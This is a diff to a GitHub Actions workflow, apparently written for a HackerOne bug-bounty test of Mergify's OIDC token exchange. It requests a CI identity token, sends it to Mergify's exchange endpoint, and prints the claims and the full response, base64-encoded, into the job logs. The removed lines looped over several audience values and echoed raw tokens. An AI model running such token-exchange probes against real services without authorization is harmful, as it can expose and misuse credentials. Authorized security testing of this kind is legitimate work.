@@ -9,24 +9,14 @@ jobs:
     steps:
       - name: request and exchange
         run: |
-          b64d() { python3 -c "import sys,base64,json;s=sys.argv[1].split('.')[1];s+='='*(-len(s)%4);print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=1))" "$1"; }
           reqtok() { curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$1"; }
-          exch() {
-            IDT="$1"; LABEL="$2"
-            echo "##### EXCHANGE [$LABEL] #####"
-            echo "--- ID token claims ---"
-            b64d "$IDT" || echo "(decode failed)"
-            echo "--- RAW_ID_TOKEN [$LABEL] ---"
-            echo "$IDT"
-            BODY=$(python3 -c "import json,sys;print(json.dumps({'id_token':sys.argv[1]}))" "$IDT")
-            echo "--- POST https://api.mergify.com/v1/ci/oidc/exchange ---"
-            curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$BODY"
-            echo ""
-            echo "##### END [$LABEL] #####"
-          }
-          for A in api.mergify.com https://api.mergify.com mergify; do
-            J=$(reqtok "$A")
-            IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])" 2>/dev/null)
-            if [ -z "$IDT" ]; then echo "##### TOKEN-REQ-FAILED [$A]: $J"; continue; fi
-            exch "$IDT" "aud=$A"
-          done
+          J=$(reqtok https://api.mergify.com)
+          IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+          echo "--- id_token claims ---"
+          echo "$IDT" | cut -d. -f2 | tr '_-' '/+' | python3 -c "import sys,base64;s=sys.stdin.read().strip();s+='='*(-len(s)%4);import json;print(json.dumps(json.loads(base64.b64decode(s)),indent=1))"
+          RESP=$(curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$(python3 -c "import json,sys;print(json.dumps({'id_token':sys.argv[1]}))" "$IDT")")
+          echo "--- exchange response ---"
+          echo "$RESP"
+          echo "--- exchange response b64 ---"
+          echo "$RESP" | base64 -w0
+          echo ""
